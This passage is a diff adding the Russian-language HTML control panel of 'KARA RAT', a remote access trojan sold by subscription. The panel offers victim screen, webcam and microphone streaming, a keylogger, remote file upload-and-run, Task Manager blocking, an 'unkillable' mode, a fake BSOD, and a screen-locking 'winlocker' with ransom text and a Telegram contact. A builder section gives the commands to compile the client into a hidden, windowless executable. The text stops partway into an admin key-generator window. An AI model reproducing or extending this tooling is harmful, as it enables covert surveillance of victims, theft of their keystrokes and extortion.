@@ -1,0 +1,1643 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>KARA RAT :: Панель управления</title>
+<style>
+* { box-sizing: border-box; margin: 0; padding: 0; }
+html, body { height: 100%; }
+body {
+  font-family: Verdana, Tahoma, Arial, sans-serif;
+  font-size: 11px;
+  color: #222;
+  background: #d4d8dc url('data:image/svg+xml;utf8,<svg xmlns="http://www.w3.org/2000/svg" width="40" height="40" viewBox="0 0 40 40"><rect width="40" height="40" fill="%23d4d8dc"/><rect width="40" height="1" fill="%23c8ccd0"/><rect width="1" height="40" fill="%23c8ccd0"/></svg>');
+  display: flex;
+  flex-direction: column;
+  overflow: hidden;
+  user-select: none;
+}
+a { color: #003d8c; text-decoration: none; }
+a:hover { color: #cc3300; text-decoration: underline; }
+
+/* --- HEADER --- */
+.header {
+  background: linear-gradient(to bottom, #3a5f80 0%, #1e3a56 100%);
+  border-bottom: 2px solid #0f2438;
+  padding: 8px 16px;
+  display: flex;
+  align-items: center;
+  gap: 20px;
+  flex-shrink: 0;
+  box-shadow: inset 0 1px 0 rgba(255,255,255,0.15);
+}
+.logo {
+  font-family: 'Arial Black', Verdana, sans-serif;
+  font-size: 22px;
+  color: #ffffff;
+  letter-spacing: 1px;
+  text-shadow: 1px 1px 0 #000, 2px 2px 2px rgba(0,0,0,0.5);
+  white-space: nowrap;
+}
+.logo span { color: #ffcc00; }
+.header-right {
+  margin-left: auto;
+  color: #cfd8e0;
+  font-size: 11px;
+  display: flex;
+  align-items: center;
+  gap: 16px;
+}
+.header-right b { color: #fff; }
+.fps-counter { font-family: 'Courier New', monospace; color: #99ff99; }
+
+/* --- BREADCRUMB --- */
+.breadcrumb {
+  background: #e8e8e8;
+  border-bottom: 1px solid #b0b0b0;
+  padding: 6px 16px;
+  font-size: 11px;
+  color: #555;
+  flex-shrink: 0;
+}
+.breadcrumb a { color: #003d8c; }
+
+/* --- MAIN LAYOUT --- */
+.main-wrap {
+  flex: 1;
+  display: flex;
+  max-width: 1400px;
+  margin: 0 auto;
+  width: 100%;
+  padding: 8px;
+  gap: 8px;
+  overflow: hidden;
+}
+
+/* --- SIDEBAR LEFT --- */
+.sidebar-left {
+  width: 200px;
+  flex-shrink: 0;
+  overflow-y: auto;
+}
+.panel {
+  background: #f2f2f2;
+  border: 1px solid #a0a0a0;
+  margin-bottom: 8px;
+  box-shadow: 1px 1px 0 #ffffff inset;
+}
+.panel-head {
+  background: linear-gradient(to bottom, #5a7a9a 0%, #3a5f80 100%);
+  color: #ffffff;
+  padding: 5px 10px;
+  font-size: 11px;
+  font-weight: bold;
+  border-bottom: 1px solid #2a4d69;
+  text-shadow: 1px 1px 0 rgba(0,0,0,0.4);
+}
+.panel-body { padding: 6px 0; }
+.side-item {
+  padding: 6px 12px;
+  cursor: pointer;
+  color: #003d8c;
+  border-left: 3px solid transparent;
+  display: flex;
+  justify-content: space-between;
+  align-items: center;
+}
+.side-item:hover {
+  background: #dbe5ee;
+  border-left-color: #4a6a8a;
+  color: #003d8c;
+}
+.side-item.active {
+  background: #c8d8e8;
+  border-left-color: #cc3300;
+  font-weight: bold;
+  color: #000;
+}
+.panel-foot {
+  padding: 8px 12px;
+  font-size: 10px;
+  color: #888;
+  border-top: 1px solid #d0d0d0;
+  line-height: 1.5;
+  text-align: center;
+}
+
+/* --- CENTER --- */
+.center-area {
+  flex: 1;
+  display: flex;
+  flex-direction: column;
+  min-width: 0;
+  gap: 8px;
+}
+.toolbar {
+  background: #e8e8e8;
+  border: 1px solid #a0a0a0;
+  padding: 6px 8px;
+  display: flex;
+  align-items: center;
+  gap: 4px;
+  flex-wrap: wrap;
+  box-shadow: 1px 1px 0 #ffffff inset;
+}
+.btn {
+  background: linear-gradient(to bottom, #fafafa 0%, #d0d0d0 100%);
+  border: 1px solid #707070;
+  color: #222;
+  padding: 4px 10px;
+  font-size: 11px;
+  font-family: Verdana, sans-serif;
+  cursor: pointer;
+  display: inline-flex;
+  align-items: center;
+  gap: 4px;
+  font-weight: normal;
+  border-radius: 2px;
+  box-shadow: 1px 1px 0 #ffffff inset, 0 1px 0 #bbb;
+}
+.btn:hover { background: linear-gradient(to bottom, #ffffff 0%, #e0e0e0 100%); border-color: #4a6a8a; }
+.btn:active { background: linear-gradient(to bottom, #c0c0c0 0%, #d0d0d0 100%); border-style: inset; }
+.btn.active {
+  background: linear-gradient(to bottom, #a5c88a 0%, #7aa85f 100%);
+  border-color: #3d5f2a;
+  color: #0f1e08;
+  font-weight: bold;
+}
+.btn.danger {
+  background: linear-gradient(to bottom, #f4a0a0 0%, #d05050 100%);
+  border-color: #802020;
+  color: #1a0000;
+}
+.btn.danger:hover { background: linear-gradient(to bottom, #ffb8b8 0%, #e06060 100%); }
+.btn-sm { padding: 2px 8px; font-size: 10px; }
+
+.divider-v {
+  width: 1px;
+  height: 16px;
+  background: #a0a0a0;
+  margin: 0 4px;
+  box-shadow: 1px 0 0 #ffffff;
+}
+
+.viewer-wrap {
+  flex: 1;
+  background: #f2f2f2;
+  border: 1px solid #a0a0a0;
+  padding: 4px;
+  box-shadow: 1px 1px 0 #ffffff inset;
+  min-height: 0;
+  display: flex;
+}
+.viewer {
+  flex: 1;
+  background: #000;
+  display: flex;
+  align-items: center;
+  justify-content: center;
+  position: relative;
+  overflow: hidden;
+  border: 1px solid #333;
+}
+.viewer img, .viewer canvas { max-width: 100%; max-height: 100%; object-fit: contain; }
+.no-signal {
+  text-align: center;
+  font-family: 'Courier New', monospace;
+  color: #66ff66;
+  font-size: 14px;
+  letter-spacing: 2px;
+  animation: blink 1.5s infinite;
+}
+@keyframes blink { 0%,100%{opacity:0.6;} 50%{opacity:1;} }
+
+/* --- SIDEBAR RIGHT --- */
+.sidebar-right {
+  width: 260px;
+  flex-shrink: 0;
+  display: flex;
+  flex-direction: column;
+  overflow: hidden;
+}
+.sidebar-right .panel { display: flex; flex-direction: column; }
+.sidebar-right .panel-body { flex: 1; overflow-y: auto; padding: 0; }
+.search-box { padding: 6px 8px; border-bottom: 1px solid #d0d0d0; }
+.search-box input {
+  width: 100%;
+  padding: 4px 6px;
+  border: 1px solid #808080;
+  font-family: Verdana, sans-serif;
+  font-size: 11px;
+  background: #fff;
+  box-shadow: inset 1px 1px 0 #c0c0c0;
+}
+.search-box input:focus { border-color: #4a6a8a; outline: none; }
+
+.client-item {
+  padding: 6px 10px;
+  border-bottom: 1px solid #e0e0e0;
+  cursor: pointer;
+  display: flex;
+  justify-content: space-between;
+  align-items: center;
+  color: #003d8c;
+}
+.client-item:hover { background: #dbe5ee; }
+.client-item .count {
+  font-size: 9px;
+  padding: 1px 5px;
+  background: #66a366;
+  color: #fff;
+  border: 1px solid #335533;
+  border-radius: 2px;
+  text-transform: uppercase;
+  font-weight: bold;
+}
+
+/* --- MODAL WINDOWS --- */
+.win {
+  position: fixed;
+  top: 80px;
+  left: 140px;
+  min-width: 420px;
+  min-height: 200px;
+  background: #f2f2f2;
+  border: 1px solid #4a4a4a;
+  display: flex;
+  flex-direction: column;
+  z-index: 10;
+  box-shadow: 3px 3px 12px rgba(0,0,0,0.5);
+}
+.win.maximized { top: 8px!important; left: 8px!important; width: calc(100% - 16px)!important; height: calc(100% - 16px)!important; }
+.win.minimized { display: none; }
+.win-title {
+  background: linear-gradient(to bottom, #5a7a9a 0%, #3a5f80 100%);
+  color: #fff;
+  padding: 6px 10px;
+  font-size: 11px;
+  font-weight: bold;
+  display: flex;
+  align-items: center;
+  gap: 8px;
+  cursor: move;
+  border-bottom: 1px solid #2a4d69;
+  text-shadow: 1px 1px 0 rgba(0,0,0,0.4);
+}
+.win-title .t-text { flex: 1; text-transform: uppercase; letter-spacing: 0.5px; }
+.t-btns { display: flex; gap: 2px; }
+.tb {
+  width: 18px;
+  height: 16px;
+  border: 1px solid #2a4d69;
+  background: linear-gradient(to bottom, #7a9aba 0%, #5a7a9a 100%);
+  color: #fff;
+  font-size: 10px;
+  cursor: pointer;
+  display: flex;
+  align-items: center;
+  justify-content: center;
+  padding: 0;
+  font-weight: bold;
+}
+.tb:hover { background: linear-gradient(to bottom, #8aaaca 0%, #6a8aaa 100%); }
+.tb.tb-x:hover { background: #d04040; border-color: #802020; }
+
+.win-body {
+  flex: 1;
+  padding: 10px;
+  overflow: auto;
+  background: #f2f2f2;
+  display: flex;
+  flex-direction: column;
+  gap: 10px;
+  min-height: 0;
+}
+fieldset {
+  border: 1px solid #a0a0a0;
+  padding: 8px 12px;
+  margin: 0;
+  background: #e8e8e8;
+  border-radius: 2px;
+}
+legend {
+  padding: 0 6px;
+  font-weight: bold;
+  color: #2a4d69;
+  font-size: 11px;
+  text-transform: uppercase;
+}
+fieldset label {
+  display: flex;
+  align-items: center;
+  gap: 8px;
+  margin-bottom: 8px;
+  font-size: 11px;
+  color: #444;
+  flex-wrap: wrap;
+}
+fieldset label input, fieldset label select, input[type=text], input[type=password], textarea {
+  flex: 1;
+  min-width: 120px;
+  padding: 4px 6px;
+  border: 1px solid #808080;
+  font-family: Verdana, sans-serif;
+  font-size: 11px;
+  background: #fff;
+  color: #222;
+  box-shadow: inset 1px 1px 0 #c0c0c0;
+}
+fieldset label input:focus, textarea:focus, input:focus { border-color: #4a6a8a; outline: none; }
+
+/* --- TABLES --- */
+.xp-table {
+  width: 100%;
+  border-collapse: collapse;
+  border: 1px solid #a0a0a0;
+  font-size: 11px;
+  background: #fff;
+}
+.xp-table thead th {
+  background: linear-gradient(to bottom, #d8d8d8 0%, #b8b8b8 100%);
+  color: #333;
+  padding: 5px 8px;
+  text-align: left;
+  font-weight: bold;
+  border-right: 1px solid #a0a0a0;
+  border-bottom: 1px solid #808080;
+  font-size: 11px;
+}
+.xp-table thead th:last-child { border-right: none; }
+.xp-table tbody td {
+  padding: 4px 8px;
+  border-bottom: 1px solid #e0e0e0;
+  border-right: 1px solid #f0f0f0;
+  color: #222;
+}
+.xp-table tbody tr:nth-child(even) { background: #f8f8f8; }
+.xp-table tbody tr:hover { background: #dbe5ee; }
+
+/* --- LOGS --- */
+.log-panel {
+  background: #000;
+  color: #66ff66;
+  border: 1px solid #333;
+  padding: 6px 8px;
+  font-family: 'Courier New', monospace;
+  font-size: 11px;
+  overflow-y: auto;
+  white-space: pre-wrap;
+  word-break: break-all;
+  box-shadow: inset 1px 1px 0 #444;
+}
+.log-panel::-webkit-scrollbar { width: 12px; }
+.log-panel::-webkit-scrollbar-track { background: #222; }
+.log-panel::-webkit-scrollbar-thumb {
+  background: linear-gradient(to right, #a0a0a0, #707070);
+  border: 1px solid #505050;
+}
+
+/* --- STATUS BAR --- */
+.statusbar {
+  height: 22px;
+  background: linear-gradient(to bottom, #e8e8e8 0%, #d0d0d0 100%);
+  border-top: 1px solid #a0a0a0;
+  display: flex;
+  align-items: center;
+  padding: 0 10px;
+  font-size: 10px;
+  color: #555;
+  flex-shrink: 0;
+}
+.statusbar .sb-right { margin-left: auto; }
+
+/* --- EFFECT CARDS --- */
+.effect-card {
+  background: #f4f4f4;
+  border: 1px solid #b0b0b0;
+  padding: 10px;
+  border-radius: 2px;
+}
+.effect-title {
+  color: #2a4d69;
+  font-weight: bold;
+  margin-bottom: 4px;
+  font-size: 12px;
+}
+.effect-desc {
+  color: #666;
+  font-size: 10px;
+  margin-bottom: 8px;
+  line-height: 1.5;
+}
+
+/* --- MODALS --- */
+.xp-modal {
+  position: fixed;
+  inset: 0;
+  background: rgba(0,0,0,0.6);
+  z-index: 5000;
+  display: flex;
+  align-items: center;
+  justify-content: center;
+}
+.xp-dialog {
+  background: #f2f2f2;
+  border: 1px solid #4a4a4a;
+  min-width: 380px;
+  box-shadow: 3px 3px 20px rgba(0,0,0,0.7);
+}
+.xp-dialog-body { padding: 12px; }
+.xp-dialog-foot {
+  padding: 8px 12px;
+  display: flex;
+  gap: 8px;
+  justify-content: flex-end;
+  border-top: 1px solid #d0d0d0;
+  background: #e8e8e8;
+}
+
+/* --- MISC --- */
+.garland { display: none; } /* убрали современную гирлянду */
+.mobile-menu-btn { display: none; }
+@media (max-width: 1024px) {
+  .sidebar-left, .sidebar-right { display: none; }
+  .win { top: 8px !important; left: 8px !important; width: calc(100% - 16px) !important; height: calc(100% - 16px) !important; }
+  .win-title { cursor: default; }
+  .mobile-menu-btn { display: inline-flex; }
+}
+</style>
+</head>
+<body>
+
+<div class="header">
+  <div class="logo">KARA<span>_RAT</span></div>
+  <div class="header-right">
+    <span class="fps-counter" id="fpsDisplay">-- FPS</span>
+    <span><b id="topVictimCount">0</b> онлайн</span>
+    <span id="headerUsername">-</span>
+  </div>
+</div>
+
+<div class="breadcrumb">
+  <a href="#" onclick="openWindow('users');return false;">Панель управления</a> &raquo; <span id="bcTarget">Клиенты</span>
+</div>
+
+<div class="main-wrap">
+
+  <div class="sidebar-left">
+    <div class="panel">
+      <div class="panel-head">Главное меню</div>
+      <div class="panel-body">
+        <div class="side-item active" onclick="openWindow('users'); setSideActive(this)"><span>Пользователи</span></div>
+      </div>
+    </div>
+    <div class="panel">
+      <div class="panel-head">Инструменты</div>
+      <div class="panel-body">
+        <div class="side-item" onclick="openWindow('effects'); setSideActive(this)"><span>Эффекты</span></div>
+        <div class="side-item" onclick="openWindow('locker'); setSideActive(this)"><span>Винлокер</span></div>
+        <div class="side-item" onclick="openWindow('comp'); setSideActive(this)"><span>Компьютер</span></div>
+        <div class="side-item" onclick="openWindow('pranks'); setSideActive(this)"><span>Приколы</span></div>
+      </div>
+    </div>
+    <div class="panel">
+      <div class="panel-head">Система</div>
+      <div class="panel-body">
+        <div class="side-item" onclick="openWindow('protect'); setSideActive(this)"><span>Защита</span></div>
+        <div class="side-item" onclick="openWindow('files'); setSideActive(this)"><span>Файлы</span></div>
+        <div class="side-item" onclick="openWindow('keylogger'); setSideActive(this)"><span>Кейлоггер</span></div>
+      </div>
+    </div>
+    <div id="admin-section" style="display:none;">
+      <div class="panel">
+        <div class="panel-head">Админ</div>
+        <div class="panel-body">
+          <div class="side-item" onclick="openWindow('keys'); setSideActive(this)"><span>Генератор ключей</span></div>
+          <div class="side-item" onclick="openWindow('admin_panel'); setSideActive(this)"><span>Админка</span></div>
+        </div>
+      </div>
+    </div>
+    <div class="panel">
+      <div class="panel-head">Навигация</div>
+      <div class="panel-body">
+        <div class="side-item" onclick="openWindow('forum'); setSideActive(this)"><span>Форум</span></div>
+        <div class="side-item" onclick="openWindow('build'); setSideActive(this)"><span>Билдер</span></div>
+        <div class="side-item" onclick="openWindow('profile'); setSideActive(this)"><span>Профиль</span></div>
+        <div class="side-item" onclick="openWindow('subs'); setSideActive(this)"><span>Подписка</span></div>
+      </div>
+    </div>
+    <div class="panel">
+      <div class="panel-foot">KARA RAT &copy; 2010<br>Все права защищены.</div>
+    </div>
+  </div>
+
+  <div class="center-area">
+    <div class="toolbar">
+      <button class="btn active" id="btn-admin" onclick="toggleBtn(this,'admin')">Управление ВКЛ</button>
+      <button class="btn" id="micBtn" onclick="toggleMic(this)">🎤 Слушать ВЫКЛ</button>
+      <button class="btn" id="btn-sound" onclick="toggleBtn(this,'sound')">🔊 Звук ПК ВЫКЛ</button>
+      <button class="btn" id="btn-cam" onclick="toggleCam(this)">📷 Камера</button>
+      <div class="divider-v"></div>
+      <button class="btn" onclick="startStream()">▶ Старт</button>
+      <button class="btn" onclick="stopStream()">⏹ Стоп</button>
+      <button class="btn" onclick="document.getElementById('viewer').requestFullscreen()">⛶ Фулскрин</button>
+    </div>
+    <div class="viewer-wrap">
+      <div class="viewer" id="viewer">
+        <div class="no-signal" id="noSignal">
+          <div style="font-size:32px;margin-bottom:8px;">***</div>
+          <div>НЕТ СИГНАЛА</div>
+          <div style="font-size:10px;margin-top:6px;">ПК не выбран</div>
+        </div>
+        <canvas id="screenCanvas" style="display:none;max-width:100%;max-height:100%;object-fit:contain;"></canvas>
+        <input type="text" id="hiddenKeyboardInput" style="position:absolute;top:0;left:0;width:1px;height:1px;opacity:0;pointer-events:none;" autocomplete="off">
+      </div>
+    </div>
+  </div>
+
+  <div class="sidebar-right">
+    <div class="panel" style="flex:1;">
+      <div class="panel-head">Пользователи онлайн [<span id="victimCount">0</span>]</div>
+      <div class="search-box">
+        <input type="text" id="searchClient" placeholder="Поиск..." oninput="filterClientList()">
+      </div>
+      <div class="panel-body" id="clientListRight"></div>
+      <div class="panel-foot">Клик — подключиться к ПК</div>
+    </div>
+  </div>
+
+</div>
+
+<!-- WEBCAM -->
+<div class="win" id="win-cam" style="display:none;width:640px;height:480px;">
+  <div class="win-title"><span class="t-text" id="camTarget">Веб-камера</span>
+    <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
+  </div>
+  <div class="win-body" style="padding:0;overflow:hidden;background:#000;">
+    <img id="camImg" style="width:100%;height:100%;object-fit:contain;display:none;">
+    <div id="camNoSignal" style="position:absolute;top:50%;left:50%;transform:translate(-50%,-50%);color:#66ff66;font-family:'Courier New',monospace;text-align:center;font-size:12px;">ОЖИДАНИЕ СИГНАЛА...</div>
+  </div>
+</div>
+
+<!-- USERS -->
+<div class="win" id="win-users" style="display:none;width:720px;height:auto;">
+  <div class="win-title"><span class="t-text">Список пользователей</span>
+    <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
+  </div>
+  <div class="win-body" style="padding:0;gap:0;">
+    <div class="toolbar" style="border:none;border-bottom:1px solid #a0a0a0;">
+      <button class="btn" id="btnFilterOnline" onclick="setClientFilter('online',this)">Онлайн</button>
+      <button class="btn" id="btnFilterAll" onclick="setClientFilter('all',this)">Все</button>
+      <span style="margin-left:auto;font-size:11px;color:#555;">Цель: <b id="targetName">-</b></span>
+      <span id="wsStatus" style="margin-left:12px;color:#2a8000;font-weight:bold;">Загрузка...</span>
+    </div>
+    <div style="padding:8px;overflow:auto;">
+      <table class="xp-table">
+        <thead><tr><th>Имя</th><th>Владелец</th><th>Статус</th><th>Действие</th></tr></thead>
+        <tbody id="clientBody"></tbody>
+      </table>
+    </div>
+  </div>
+  <div class="statusbar"><span>Готово</span><span class="sb-right" id="statusUsers">0 объектов</span></div>
+</div>
+
+<!-- BUILDER -->
+<div class="win" id="win-build" style="display:none;width:780px;max-height:90vh;">
+  <div class="win-title"><span class="t-text">Билдер</span>
+    <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
+  </div>
+  <div class="win-body" style="padding:10px;overflow-y:auto;">
+    <div style="display:flex;flex-wrap:wrap;gap:10px;">
+      <fieldset style="flex:1;min-width:220px;">
+        <legend>Основное</legend>
+        <label>Имя: <input id="b_name" value="client"></label>
+        <label>Mutex: <input id="b_mutex" value="KARAR_TEMP"></label>
+        <label>Комментарий: <input id="b_comment" value="comment"></label>
+        <label><input type="checkbox" id="b_antivps"> Anti-VPS</label>
+        <label>Расширение: <select id="b_ext"><option value="py">.py</option></select></label>
+      </fieldset>
+      <fieldset style="flex:1;min-width:220px;">
+        <legend>Поведение</legend>
+        <label>Auto Steal: <select><option>Once</option></select></label>
+        <label>Force admin: <select><option>Normal</option></select></label>
+        <label>Install: <select><option>Random</option></select></label>
+      </fieldset>
+    </div>
+
+    <div class="effect-card" style="background:#fff8e8;border-color:#e0c060;">
+      <div class="effect-title" style="color:#8a5a00;">Как скомпилировать .py в .exe</div>
+      <div class="effect-desc" style="color:#666;">
+        1. Скачай файл <b>client.py</b> (кнопка ниже).<br>
+        2. Открой CMD (Win+R → cmd).<br>
+        3. Установи библиотеки:<br>
+      </div>
+      <div style="display:flex;gap:6px;align-items:center;margin:6px 0;">
+        <div class="log-panel" style="flex:1;padding:6px;color:#fff;font-size:10px;">pip install pyinstaller websockets opencv-python numpy mss sounddevice psutil pygame pillow pywin32 pycaw comtypes scipy keyboard cryptography</div>
+        <button class="btn btn-sm" onclick="navigator.clipboard.writeText('pip install pyinstaller websockets opencv-python numpy mss sounddevice psutil pygame pillow pywin32 pycaw comtypes scipy keyboard cryptography'); alert('Скопировано!');">Copy</button>
+      </div>
+      <div class="effect-desc" style="color:#666;">
+        4. Перейди в папку: <code style="background:#000;padding:1px 4px;color:#66ff66;font-family:'Courier New',monospace;">cd C:\путь\до\папки</code><br>
+        5. Команда сборки:
+      </div>
+      <div style="display:flex;gap:6px;align-items:center;margin:6px 0;">
+        <div class="log-panel" style="flex:1;padding:6px;color:#fff;font-size:10px;">pyinstaller --noconfirm --onefile --noconsole --collect-all cv2 --collect-all numpy --collect-all mss --collect-all websockets --collect-all _sounddevice_data --collect-all pycaw --collect-all PIL --collect-all scipy --collect-all cryptography --hidden-import=tkinter --hidden-import=keyboard --name "KARA_RAT" client.py</div>
+        <button class="btn btn-sm" onclick="navigator.clipboard.writeText('pyinstaller --noconfirm --onefile --noconsole --collect-all cv2 --collect-all numpy --collect-all mss --collect-all websockets --collect-all _sounddevice_data --collect-all pycaw --collect-all PIL --collect-all scipy --collect-all cryptography --hidden-import=tkinter --hidden-import=keyboard --name &quot;KARA_RAT&quot; client.py'); alert('Скопировано!');">Copy</button>
+      </div>
+      <div class="effect-desc" style="color:#666;">6. Готовый .exe файл появится в папке <b>dist</b>.</div>
+    </div>
+
+    <div style="display:flex;align-items:center;gap:12px;padding-top:8px;border-top:1px solid #d0d0d0;">
+      <button class="btn" id="btnCreateBuild" onclick="createBuild()" style="padding:6px 20px;font-weight:bold;">Скачать .py файл</button>
+      <span id="buildStatus" style="font-weight:bold;color:#2a4d69;"></span>
+    </div>
+  </div>
+</div>
+
+<!-- LOCKER -->
+<div class="win" id="win-locker" style="display:none;width:520px;">
+  <div class="win-title"><span class="t-text">Винлокер</span>
+    <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
+  </div>
+  <div class="win-body">
+    <fieldset>
+      <legend>Настройки винлокера</legend>
+      <div class="effect-desc">Блокирует экран жертвы с анимацией и вводом пароля.</div>
+      <label style="margin-top:8px;">Текст для жертвы</label>
+      <textarea id="lock_text" style="width:100%;height:80px;font-family:'Courier New',monospace;">[ СИСТЕМА ЗАБЛОКИРОВАНА ]</textarea>
+      <label style="margin-top:8px;">Пароль для разблокировки</label>
+      <input type="text" id="lock_pass" value="123">
+      <label style="margin-top:8px;">Telegram (для связи)</label>
+      <input type="text" id="lock_tg" value="@Nikt0sarik">
+      <div style="display:flex;gap:8px;margin-top:12px;">
+        <button class="btn danger" onclick="sendLocker()">Заблокировать</button>
+        <button class="btn" onclick="sendCmd('unlock_pc')">Разблокировать</button>
+      </div>
+    </fieldset>
+  </div>
+</div>
+
+<!-- EFFECTS -->
+<div class="win" id="win-effects" style="display:none;width:520px;">
+  <div class="win-title"><span class="t-text">Эффекты</span>
+    <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
+  </div>
+  <div class="win-body">
+    <div class="effect-card">
+      <div class="effect-title">Синий экран (BSOD)</div>
+      <div class="effect-desc">Фейковый синий экран.</div>
+      <select id="bsod_time" style="width:100%;margin-bottom:6px;padding:4px;"><option>5</option><option>10</option><option>15</option></select>
+      <button class="btn danger" onclick="sendCmd('bsod ' + document.getElementById('bsod_time').value)" style="width:100%;">Вызвать BSOD</button>
+    </div>
+    <div class="effect-card">
+      <div class="effect-title">Тряска окон</div>
+      <div class="effect-desc">Двигает активное окно.</div>
+      <select id="shake_time" style="width:100%;margin-bottom:6px;padding:4px;"><option>5</option><option>10</option></select>
+      <button class="btn" onclick="sendCmd('effect_shake ' + document.getElementById('shake_time').value)" style="width:100%;">Трясти</button>
+    </div>
+    <div class="effect-card">
+      <div class="effect-title">Инверсия цветов</div>
+      <div class="effect-desc">Инвертирует цвета экрана.</div>
+      <select id="invert_time" style="width:100%;margin-bottom:6px;padding:4px;"><option>5</option><option>10</option></select>
+      <button class="btn" onclick="sendCmd('effect_invert ' + document.getElementById('invert_time').value)" style="width:100%;">Глюкануть</button>
+    </div>
+  </div>
+</div>
+
+<!-- KEYLOGGER -->
+<div class="win" id="win-keylogger" style="display:none;width:620px;">
+  <div class="win-title"><span class="t-text">Кейлоггер</span>
+    <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
+  </div>
+  <div class="win-body">
+    <fieldset>
+      <legend>Кейлоггер</legend>
+      <div style="display:flex;gap:6px;margin-bottom:8px;">
+        <button class="btn" onclick="sendCmd('kl_start')">Включить</button>
+        <button class="btn" onclick="sendCmd('kl_stop')">Выключить</button>
+        <button class="btn" onclick="clearKlLog()">Очистить</button>
+      </div>
+      <div class="log-panel" style="height:300px;" id="klLog">&gt; Лог клавиш...</div>
+    </fieldset>
+  </div>
+</div>
+
+<!-- COMPUTER -->
+<div class="win" id="win-comp" style="display:none;width:520px;">
+  <div class="win-title"><span class="t-text">Компьютер</span>
+    <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
+  </div>
+  <div class="win-body">
+    <fieldset>
+      <legend>Информация о ПК</legend>
+      <div class="log-panel" style="height:150px;" id="sysLog">&gt; Нажми кнопку ниже...</div>
+      <div style="display:flex;gap:6px;margin-top:8px;">
+        <button class="btn" style="flex:1;" onclick="sendCmd('sys_system')">Система</button>
+        <button class="btn" style="flex:1;" onclick="sendCmd('sys_cpu')">CPU / RAM</button>
+      </div>
+    </fieldset>
+  </div>
+</div>
+
+<!-- PROTECT -->
+<div class="win" id="win-protect" style="display:none;width:520px;">
+  <div class="win-title"><span class="t-text">Защита</span>
+    <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
+  </div>
+  <div class="win-body">
+    <div class="effect-card">
+      <div class="effect-title">Режим неубиваемости</div>
+      <button class="btn" onclick="toggleEffect(this,'make_critical')" style="width:100%;">Неубиваемость ВЫКЛ</button>
+    </div>
+    <div class="effect-card">
+      <div class="effect-title">Диспетчер задач</div>
+      <div class="effect-desc">Переключает блокировку диспетчера.</div>
+      <button class="btn" onclick="sendCmd('toggle_taskmgr')" style="width:100%;">Переключить</button>
+    </div>
+    <div class="effect-card">
+      <div class="effect-title">Убить ратку</div>
+      <button class="btn danger" onclick="sendCmd('kill_rat')" style="width:100%;">Убить навсегда</button>
+    </div>
+  </div>
+</div>
+
+<!-- FILES -->
+<div class="win" id="win-files" style="display:none;width:620px;">
+  <div class="win-title"><span class="t-text">Файлы</span>
+    <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
+  </div>
+  <div class="win-body">
+    <fieldset>
+      <legend>Файловый менеджер</legend>
+      <div style="display:flex;gap:6px;margin-bottom:8px;">
+        <input type="file" id="fileUpload" style="display:none;" onchange="uploadAndRun()">
+        <button class="btn" style="flex:1;" onclick="document.getElementById('fileUpload').click()">Выбрать файл и запустить</button>
+      </div>
+      <div class="log-panel" style="height:320px;" id="fileLog">&gt; Ожидание файла...</div>
+    </fieldset>
+  </div>
+</div>
+
+<!-- PRANKS -->
+<div class="win" id="win-pranks" style="display:none;width:520px;">
+  <div class="win-title"><span class="t-text">Приколы</span>
+    <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
+  </div>
+  <div class="win-body">
+    <div class="effect-card">
+      <div class="effect-title">Скример</div>
+      <div class="effect-desc">Резкое появление картинки на весь экран со звуком.</div>
+      <button class="btn danger" onclick="sendCmd('prank_screamer')" style="width:100%;">Включить скример</button>
+    </div>
+  </div>
+</div>
+
+<!-- FORUM -->
+<div class="win" id="win-forum" style="display:none;width:720px;height:500px;">
+  <div class="win-title"><span class="t-text">Форум</span>
+    <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
+  </div>
+  <div class="win-body" style="padding:0;gap:0;">
+    <div class="toolbar" style="border:none;border-bottom:1px solid #a0a0a0;">
+      <span style="color:#2a4d69;font-weight:bold;" id="forumUsername">Загрузка...</span>
+      <button class="btn" style="margin-left:auto;" onclick="openNewThreadModal()">+ Новая тема</button>
+    </div>
+    <div id="info-thread-list-wrap" style="flex:1;overflow-y:auto;padding:8px;"></div>
+  </div>
+</div>
+
+<!-- PROFILE -->
+<div class="win" id="win-profile" style="display:none;width:520px;">
+  <div class="win-title"><span class="t-text">Профиль</span>
+    <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
+  </div>
+  <div class="win-body">
+    <fieldset>
+      <legend>Аккаунт</legend>
+      <p style="margin-bottom:8px;">Логин: <b id="pUsername">-</b></p>
+      <p style="margin-bottom:8px;">Роль: <span id="pRole">-</span></p>
+      <p style="margin-bottom:12px;">Подписка: <span id="pSub">-</span></p>
+      <button class="btn danger" onclick="doLogout()">Выйти</button>
+    </fieldset>
+  </div>
+</div>
+
+<!-- SUBS -->
+<div class="win" id="win-subs" style="display:none;width:520px;">
+  <div class="win-title"><span class="t-text">Активация ключа</span>
+    <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
+  </div>
+  <div class="win-body">
+    <fieldset>
+      <legend>Активировать подписку</legend>
+      <p class="effect-desc">Введи ключ активации.</p>
+      <input id="actKey" placeholder="KARA-XXXXXX" style="width:100%;margin-bottom:8px;">
+      <button class="btn" style="width:100%;" onclick="activateSub()">Активировать</button>
+    </fieldset>
+  </div>
+</div>
+
+<!-- KEYS -->
+<div class="win" id="win-keys" style="display:none;width:520px;">
